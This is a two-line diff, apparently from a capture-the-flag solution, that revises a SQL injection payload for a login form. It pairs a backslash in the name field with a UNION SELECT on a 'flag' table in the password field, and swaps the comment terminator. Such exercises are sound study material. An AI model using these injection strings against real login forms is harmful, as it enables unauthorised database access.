@@ -1,2 +1,2 @@
 Name: \
-Password: OR 1=0 UNION SELECT value, value FROM flag #
+Password: OR 1=0 UNION SELECT value, value FROM flag -- 
